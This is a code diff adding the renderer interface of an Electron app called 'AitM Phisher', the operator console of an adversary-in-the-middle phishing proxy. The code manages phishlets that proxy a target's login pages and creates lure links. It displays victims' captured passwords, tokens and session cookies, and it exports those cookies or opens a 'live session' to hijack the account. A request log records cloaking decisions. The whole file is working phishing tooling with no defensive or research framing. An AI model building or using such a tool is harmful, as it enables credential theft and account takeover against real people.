@@ -1,16 +1,587 @@
 'use strict';
 
-(async function boot() {
-  const envEl = document.getElementById('env');
-  try {
-    const [info, pong] = await Promise.all([window.api.info(), window.api.ping()]);
-    document.getElementById('f-version').textContent = info.version;
-    document.getElementById('f-electron').textContent = info.electron;
-    document.getElementById('f-platform').textContent = info.platform;
-    envEl.textContent = pong === 'pong' ? 'ipc ok' : 'ipc degraded';
-    document.body.dataset.ready = 'true';
-  } catch (err) {
-    envEl.textContent = 'ipc failed';
-    console.error(err);
+// Renderer: vanilla DOM, no framework. All privileged work goes through
+// `window.api` (preload). The renderer never computes a URL itself except to
+// display one.
+
+(function () {
+  const $ = (sel) => document.querySelector(sel);
+  const $$ = (sel) => Array.from(document.querySelectorAll(sel));
+
+  const state = {
+    status: null,
+    sessions: [],
+    selectedSession: null,
+    detail: null,
+    phishlets: { loaded: [], errors: [], files: [] },
+    editor: { name: null, saved: '', dirty: false },
+    lures: [],
+    log: [],
+    engineLog: []
+  };
+
+  // ------------------------------------------------------------------ utils
+
+  function esc(s) {
+    return String(s === undefined || s === null ? '' : s)
+      .replace(/&/g, '&amp;')
+      .replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;');
   }
+
+  let toastTimer = null;
+  function toast(message, bad) {
+    const el = $('#toast');
+    el.textContent = message;
+    el.classList.toggle('bad', Boolean(bad));
+    el.classList.add('show');
+    if (toastTimer) clearTimeout(toastTimer);
+    toastTimer = setTimeout(() => el.classList.remove('show'), 2600);
+  }
+
+  function relTime(ts) {
+    if (!ts) return '-';
+    const diff = Date.now() - ts;
+    if (diff < 60_000) return `${Math.max(1, Math.round(diff / 1000))}s ago`;
+    if (diff < 3_600_000) return `${Math.round(diff / 60_000)}m ago`;
+    if (diff < 86_400_000) return `${Math.round(diff / 3_600_000)}h ago`;
+    return new Date(ts).toLocaleDateString();
+  }
+
+  function clockTime(ts) {
+    if (!ts) return '-';
+    const d = new Date(ts);
+    return d.toTimeString().slice(0, 8);
+  }
+
+  function fmtBytes(n) {
+    if (!n) return '0';
+    if (n < 1024) return `${n}B`;
+    if (n < 1024 * 1024) return `${(n / 1024).toFixed(1)}K`;
+    return `${(n / 1048576).toFixed(1)}M`;
+  }
+
+  // ------------------------------------------------------------------- tabs
+
+  $$('.tab').forEach((tab) => {
+    tab.addEventListener('click', () => {
+      $$('.tab').forEach((t) => t.classList.remove('active'));
+      $$('.pane').forEach((p) => p.classList.remove('active'));
+      tab.classList.add('active');
+      $(`#pane-${tab.dataset.tab}`).classList.add('active');
+      if (tab.dataset.tab === 'lures') renderLures();
+      if (tab.dataset.tab === 'log') renderLog();
+    });
+  });
+
+  // ----------------------------------------------------------------- status
+
+  function renderStatus() {
+    const s = state.status;
+    const dot = $('#engine-dot');
+    const env = $('#env');
+    if (!s || !s.started) {
+      dot.className = 'dot dead';
+      env.textContent = 'stopped';
+      $('#ports').innerHTML = '';
+      return;
+    }
+    dot.className = 'dot live';
+    env.textContent = s.dbKind === 'sqlite' ? 'live' : `live (${s.dbKind} store)`;
+    $('#ports').innerHTML = [
+      `https <b>${s.httpsPort}</b>`,
+      `http <b>${s.httpPort}</b>`,
+      `live <b>${s.livePort || '-'}</b>`,
+      `domain <b>${esc(s.baseDomain)}</b>`,
+      `sessions <b>${s.sessions}</b>`
+    ].join('');
+  }
+
+  // --------------------------------------------------------------- sessions
+
+  function renderSessions() {
+    const list = $('#session-list');
+    $('#session-count').textContent = state.sessions.length;
+    if (state.sessions.length === 0) {
+      list.innerHTML = '<li class="empty">No sessions yet. Send a lure.</li>';
+      return;
+    }
+    list.innerHTML = state.sessions.map((s) => {
+      const active = state.selectedSession === s.id ? 'active' : '';
+      const badge = s.status === 'captured'
+        ? '<span class="badge captured">captured</span>'
+        : '<span class="badge open">open</span>';
+      return `<li class="${active}" data-id="${esc(s.id)}">
+        <div class="s-row">
+          <span class="s-host">${esc(s.host || s.id.slice(0, 8))}</span>
+          ${badge}
+        </div>
+        <div class="s-meta">
+          <span>${esc(s.phishlet)}</span>
+          <span>${s.creds_count} creds</span>
+          <span>${s.cookie_count} cookies</span>
+          <span>${relTime(s.last_seen)}</span>
+        </div>
+      </li>`;
+    }).join('');
+
+    list.querySelectorAll('li[data-id]').forEach((li) => {
+      li.addEventListener('click', () => selectSession(li.dataset.id));
+    });
+  }
+
+  async function selectSession(id) {
+    state.selectedSession = id;
+    renderSessions();
+    const detail = await window.api.sessions.detail(id);
+    state.detail = detail;
+    renderDetail();
+  }
+
+  function renderDetail() {
+    const panel = $('#session-detail');
+    const d = state.detail;
+    if (!d) {
+      panel.innerHTML = '<div class="empty-state">Select a session to inspect credentials, cookies and exports.</div>';
+      return;
+    }
+
+    const creds = Object.entries(d.credentials || {});
+    const credHtml = creds.length === 0
+      ? '<div class="muted small">No credentials captured yet.</div>'
+      : `<div class="creds">${creds.map(([k, v]) => {
+        const secret = /pass/i.test(k);
+        return `<div class="cred${secret ? ' secret' : ''}">
+          <span class="k">${esc(k)}</span>
+          <span class="v">${esc(v)}</span>
+          <button class="btn ghost small" data-copy="${esc(v)}">Copy</button>
+        </div>`;
+      }).join('')}</div>`;
+
+    const cookies = d.latestCookies ? d.latestCookies.cookies : [];
+    const cookieHtml = cookies.length === 0
+      ? '<div class="muted small">No cookie snapshot yet.</div>'
+      : `<table class="cookie-table">
+          <thead><tr><th>Name</th><th>Value</th><th>Domain</th><th>Path</th><th>Flags</th></tr></thead>
+          <tbody>${cookies.map((c) => {
+            const flags = [];
+            if (c.name.startsWith('__Host-')) flags.push('<span class="tag host">__Host-</span>');
+            if (c.name.startsWith('__Secure-')) flags.push('<span class="tag secure">__Secure-</span>');
+            if (c.secure) flags.push('<span class="tag">Secure</span>');
+            if (c.httpOnly) flags.push('<span class="tag">HttpOnly</span>');
+            const domain = c.domain || '<span class="muted">host-only</span>';
+            return `<tr>
+              <td>${esc(c.name)}</td>
+              <td class="val" title="${esc(c.value)}">${esc(c.value)}</td>
+              <td>${domain}</td>
+              <td>${esc(c.path || '/')}</td>
+              <td>${flags.join(' ') || '-'}</td>
+            </tr>`;
+          }).join('')}</tbody>
+        </table>`;
+
+    const tokens = d.captures.filter((c) => c.kind === 'token');
+    const tokenHtml = tokens.length === 0 ? '' : `
+      <div class="section">
+        <h3>Tokens</h3>
+        <div class="creds">${tokens.map((t) => `
+          <div class="cred">
+            <span class="k">${esc(t.name)}</span>
+            <span class="v">${esc(t.value)}</span>
+            <button class="btn ghost small" data-copy="${esc(t.value)}">Copy</button>
+          </div>`).join('')}</div>
+      </div>`;
+
+    panel.innerHTML = `
+      <div class="detail-head">
+        <div>
+          <h2>${esc(d.host || d.id.slice(0, 8))}</h2>
+          <div class="detail-sub">${esc(d.phishlet)} &middot; ${esc(d.id)} &middot; ${esc(d.status)}</div>
+        </div>
+        <div class="actions">
+          <button class="btn" id="act-live">Open live session</button>
+          <button class="btn ghost" id="act-cookies">Export cookies.txt</button>
+          <button class="btn ghost" id="act-curl">Export curl</button>
+          <button class="btn ghost" id="act-json">Copy JSON</button>
+        </div>
+      </div>
+
+      <div class="section">
+        <h3>Context</h3>
+        <dl class="kv">
+          <dt>First seen</dt><dd>${new Date(d.first_seen).toLocaleString()}</dd>
+          <dt>Last seen</dt><dd>${new Date(d.last_seen).toLocaleString()}</dd>
+          <dt>Client IP</dt><dd>${esc(d.ip || '-')}</dd>
+          <dt>Captures</dt><dd>${d.captures.length}</dd>
+          <dt>Snapshot cookies</dt><dd>${cookies.length}</dd>
+          <dt>User agent</dt><dd>${esc(d.user_agent || '-')}</dd>
+          <dt>Referer</dt><dd>${esc(d.referer || '-')}</dd>
+        </dl>
+      </div>
+
+      <div class="section">
+        <h3>Credentials</h3>
+        ${credHtml}
+      </div>
+
+      ${tokenHtml}
+
+      <div class="section">
+        <h3>Session cookies (snapshot ${d.latestCookies ? new Date(d.latestCookies.at).toLocaleTimeString() : 'n/a'})</h3>
+        ${cookieHtml}
+      </div>
+
+      <div class="section">
+        <h3>Capture timeline</h3>
+        <table class="cookie-table">
+          <thead><tr><th>Time</th><th>Kind</th><th>Name</th><th>Source</th><th>URL</th></tr></thead>
+          <tbody>${d.captures.map((c) => `<tr>
+            <td>${clockTime(c.at)}</td><td>${esc(c.kind)}</td><td>${esc(c.name)}</td>
+            <td>${esc(c.source)}</td><td class="val" title="${esc(c.url)}">${esc(c.url)}</td>
+          </tr>`).join('')}</tbody>
+        </table>
+      </div>
+    `;
+
+    panel.querySelectorAll('[data-copy]').forEach((btn) => {
+      btn.addEventListener('click', async () => {
+        await window.api.clipboard(btn.dataset.copy);
+        toast('Copied');
+      });
+    });
+
+    $('#act-live').addEventListener('click', async () => {
+      try {
+        const res = await window.api.sessions.openLive(d.id);
+        toast(`Live link opened (${res.cookieCount} cookies, expires in ${Math.round(res.expiresInMs / 1000)}s)`);
+      } catch (err) {
+        toast(`Open live failed: ${err.message}`, true);
+      }
+    });
+
+    $('#act-cookies').addEventListener('click', async () => {
+      try {
+        const res = await window.api.sessions.export(d.id, 'cookies.txt');
+        toast(`cookies.txt copied (${res.content.split('\n').filter((l) => l && !l.startsWith('#')).length} cookies)`);
+      } catch (err) {
+        toast(`Export failed: ${err.message}`, true);
+      }
+    });
+
+    $('#act-curl').addEventListener('click', async () => {
+      try {
+        await window.api.sessions.export(d.id, 'curl');
+        toast('curl command copied');
+      } catch (err) {
+        toast(`Export failed: ${err.message}`, true);
+      }
+    });
+
+    $('#act-json').addEventListener('click', async () => {
+      try {
+        await window.api.sessions.export(d.id, 'json');
+        toast('Session JSON copied');
+      } catch (err) {
+        toast(`Export failed: ${err.message}`, true);
+      }
+    });
+  }
+
+  async function refreshSessions() {
+    state.sessions = await window.api.sessions.list({ limit: 200, offset: 0 });
+    renderSessions();
+    if (state.selectedSession) {
+      state.detail = await window.api.sessions.detail(state.selectedSession);
+      renderDetail();
+    }
+  }
+
+  // -------------------------------------------------------------- phishlets
+
+  async function refreshPhishlets() {
+    state.phishlets = await window.api.phishlets.list();
+    const list = $('#phishlet-list');
+    const loaded = state.phishlets.loaded || [];
+    list.innerHTML = loaded.length === 0
+      ? '<li class="empty">No phishlets loaded.</li>'
+      : loaded.map((p) => {
+        const active = state.editor.name === p.name ? 'active' : '';
+        return `<li class="${active}" data-name="${esc(p.name)}">
+          <div class="s-row">
+            <span class="s-host">${esc(p.name)}</span>
+            <span class="badge">${p.hosts.length} hosts</span>
+          </div>
+          <div class="s-meta">
+            <span>${p.captureCount} captures</span>
+            <span>${esc(p.baseDomain)}</span>
+          </div>
+        </li>`;
+      }).join('');
+
+    list.querySelectorAll('li[data-name]').forEach((li) => {
+      li.addEventListener('click', () => openPhishlet(li.dataset.name));
+    });
+
+    const errs = state.phishlets.errors || [];
+    $('#phishlet-errors').innerHTML = errs.map((e) => `<div>${esc(e.message)}</div>`).join('');
+
+    const select = $('#lure-phishlet');
+    const current = select.value;
+    select.innerHTML = loaded.map((p) => `<option value="${esc(p.name)}">${esc(p.name)}</option>`).join('');
+    if (loaded.some((p) => p.name === current)) select.value = current;
+  }
+
+  async function openPhishlet(name) {
+    if (state.editor.dirty && state.editor.name && !confirm('Discard unsaved changes?')) return;
+    const file = await window.api.phishlets.read(name);
+    state.editor.name = name;
+    state.editor.saved = file.text;
+    state.editor.dirty = false;
+    $('#editor').value = file.text;
+    $('#editor-title').textContent = file.file.replace(/^.*[\\/]/, '');
+    $('#editor-dirty').textContent = '';
+    $('#editor-status').textContent = '';
+    $('#editor-status').className = 'editor-status';
+    refreshPhishlets();
+  }
+
+  function markDirty() {
+    if (!state.editor.name) return;
+    const dirty = $('#editor').value !== state.editor.saved;
+    state.editor.dirty = dirty;
+    $('#editor-dirty').textContent = dirty ? 'unsaved' : '';
+  }
+
+  $('#editor').addEventListener('input', markDirty);
+
+  $('#btn-save').addEventListener('click', async () => {
+    if (!state.editor.name) return toast('No phishlet open', true);
+    const res = await window.api.phishlets.save(state.editor.name, $('#editor').value);
+    const status = $('#editor-status');
+    if (res.ok) {
+      state.editor.saved = $('#editor').value;
+      state.editor.dirty = false;
+      $('#editor-dirty').textContent = '';
+      status.className = 'editor-status ok';
+      status.textContent = `Saved and reloaded at ${new Date().toLocaleTimeString()}`;
+      await refreshPhishlets();
+      toast(`${state.editor.name} reloaded`);
+    } else {
+      status.className = 'editor-status bad';
+      status.textContent = res.error;
+      toast('Validation failed — not saved', true);
+    }
+  });
+
+  $('#btn-revert').addEventListener('click', async () => {
+    if (!state.editor.name) return;
+    if (state.editor.dirty && !confirm('Discard unsaved changes?')) return;
+    await openPhishlet(state.editor.name);
+  });
+
+  $('#btn-new-phishlet').addEventListener('click', async () => {
+    const name = prompt('New phishlet name (lowercase, e.g. okta)');
+    if (!name) return;
+    const template = [
+      `name: ${name}`,
+      'target_domain: example.com',
+      'proxy_hosts:',
+      '  - phish_sub: login',
+      '    orig_sub: login',
+      '    domain: example.com',
+      '    landing: /',
+      'auth_urls:',
+      '  - /login',
+      'credential_keys:',
+      '  username: username',
+      '  password: password',
+      'capture:',
+      '  - name: username',
+      '    kind: credential',
+      '    where: body_form',
+      '    path: username',
+      '  - name: password',
+      '    kind: credential',
+      '    where: body_form',
+      '    path: password',
+      'inject_js: ""'
+    ].join('\n');
+    const res = await window.api.phishlets.create(template);
+    if (!res.ok) return toast(res.error, true);
+    await refreshPhishlets();
+    await openPhishlet(name);
+  });
+
+  // ------------------------------------------------------------------ lures
+
+  async function refreshLures() {
+    state.lures = await window.api.lures.list();
+    renderLures();
+  }
+
+  function renderLures() {
+    const tbody = document.querySelector('#lure-table tbody');
+    if (!tbody) return;
+    tbody.innerHTML = state.lures.length === 0
+      ? '<tr><td colspan="5" class="muted">No lures yet.</td></tr>'
+      : state.lures.map((l) => {
+        const url = `${l.target || '/'}${(l.target || '/').includes('?') ? '&' : '?'}l=${l.token}`;
+        return `<tr>
+          <td>${esc(l.label || '-')}</td>
+          <td>${esc(l.phishlet || '-')}</td>
+          <td class="url">${esc(url)}</td>
+          <td>${l.uses}${l.maxUses ? ` / ${l.maxUses}` : ''}</td>
+          <td><button class="btn danger small" data-revoke="${esc(l.token)}">Revoke</button></td>
+        </tr>`;
+      }).join('');
+
+    tbody.querySelectorAll('[data-revoke]').forEach((btn) => {
+      btn.addEventListener('click', async () => {
+        await window.api.lures.revoke(btn.dataset.revoke);
+        await refreshLures();
+        toast('Lure revoked');
+      });
+    });
+  }
+
+  $('#btn-create-lure').addEventListener('click', async () => {
+    const phishlet = $('#lure-phishlet').value;
+    if (!phishlet) return toast('No phishlet loaded', true);
+    const ttlHours = Number($('#lure-ttl').value) || 0;
+    try {
+      const lure = await window.api.lures.create({
+        phishlet,
+        path: $('#lure-path').value || '/',
+        label: $('#lure-label').value || '',
+        maxUses: Number($('#lure-uses').value) || 0,
+        ttlMs: ttlHours > 0 ? ttlHours * 3600 * 1000 : 0
+      });
+      $('#lure-output').textContent = lure.url;
+      await window.api.clipboard(lure.url);
+      await refreshLures();
+      toast('Lure created and copied');
+    } catch (err) {
+      toast(`Create failed: ${err.message}`, true);
+    }
+  });
+
+  // -------------------------------------------------------------------- log
+
+  function statusClass(code) {
+    if (!code) return '';
+    if (code < 300) return 'ok';
+    if (code < 400) return 'redirect';
+    return 'bad';
+  }
+
+  function renderLog() {
+    const el = $('#log');
+    const rows = state.log.length ? state.log : state.engineLog.map((e) => ({
+      at: Date.now(),
+      method: '-',
+      host: e.type || '',
+      url: e.message || e.reason || '',
+      status: 0,
+      cloak: e
+    }));
+    if (!rows.length) {
+      el.innerHTML = '<div class="muted small">No requests yet.</div>';
+      return;
+    }
+    el.innerHTML = rows.map((r) => {
+      const cloak = r.cloak ? `${r.cloak.gate || ''} ${r.cloak.decision || ''} ${r.cloak.reason || ''}`.trim() : '';
+      return `<div class="log-row">
+        <span class="t">${clockTime(r.at)}</span>
+        <span class="m">${esc(r.method || '-')}</span>
+        <span class="h">${esc(r.host || '')}</span>
+        <span class="u" title="${esc(r.url)}">${esc(r.url)}</span>
+        <span class="s ${statusClass(r.status)}">${r.status || '-'}</span>
+        <span class="c" title="${esc(cloak)}">${esc(cloak)}</span>
+      </div>`;
+    }).join('');
+  }
+
+  async function refreshLog() {
+    state.log = await window.api.log.recent();
+    renderLog();
+  }
+
+  // ------------------------------------------------------------- lifecycle
+
+  async function refreshAll() {
+    state.status = await window.api.engine.status();
+    renderStatus();
+    await Promise.all([refreshSessions(), refreshPhishlets(), refreshLures(), refreshLog()]);
+  }
+
+  $('#btn-refresh').addEventListener('click', async () => {
+    await refreshAll();
+    toast('Refreshed');
+  });
+
+  $('#btn-stop').addEventListener('click', async () => {
+    await window.api.engine.stop();
+    state.status = { started: false };
+    renderStatus();
+    toast('Engine stopped');
+  });
+
+  // Live events.
+  window.api.on('engine:status', (status) => {
+    state.status = status;
+    renderStatus();
+    refreshSessions();
+  });
+  window.api.on('engine:sessions', (list) => {
+    state.sessions = list;
+    renderSessions();
+  });
+  window.api.on('engine:capture', (capture) => {
+    toast(`Captured ${capture.hits.map((h) => h.name).join(', ')} on ${capture.phishlet}`);
+    refreshSessions();
+  });
+  window.api.on('engine:request', (r) => {
+    state.log.unshift(r);
+    if (state.log.length > 300) state.log.length = 300;
+    if (document.querySelector('#pane-log').classList.contains('active')) renderLog();
+  });
+  window.api.on('engine:phishlets', () => refreshPhishlets());
+  window.api.on('engine:log', (entry) => {
+    state.engineLog.push(entry);
+    if (state.engineLog.length > 500) state.engineLog.shift();
+    if (entry.type === 'error' || entry.type === 'phishlet-error') {
+      toast(entry.message || entry.detail || 'engine error', true);
+    }
+  });
+
+  // Boot.
+  (async function boot() {
+    try {
+      const info = await window.api.info();
+      document.documentElement.dataset.ready = 'true';
+      document.title = `AitM Phisher ${info.version}`;
+      await refreshAll();
+      // First-run convenience: if the engine is still starting, poll once.
+      if (!state.status.started) {
+        setTimeout(async () => {
+          state.status = await window.api.engine.status();
+          renderStatus();
+          if (state.status.started) refreshAll();
+        }, 1200);
+      }
+    } catch (err) {
+      toast(`Renderer boot failed: ${err.message}`, true);
+    }
+  })();
+
+  // Exposed for the smoke run, which drives the renderer through this object.
+  window.__aitmRenderer = {
+    state,
+    refreshAll,
+    selectSession,
+    renderDetail,
+    renderSessions,
+    renderLog
+  };
 })();
